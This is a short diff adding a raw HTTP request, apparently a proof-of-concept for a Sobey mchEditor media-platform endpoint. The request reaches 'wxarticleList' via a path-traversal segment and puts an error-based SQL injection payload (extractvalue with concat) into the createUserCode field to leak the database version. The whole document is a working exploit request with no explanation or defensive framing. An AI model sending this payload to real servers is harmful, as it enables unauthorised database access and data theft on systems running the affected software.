@@ -1,0 +1,3 @@
+POST /sobey-mchEditor/mch/statistics/js/../wxarticleList HTTP/1.1
+
+createUserCode=1'+and+extractvalue(1,concat(0x7e,@version))+and '1'='1&token=1&siteCode=1
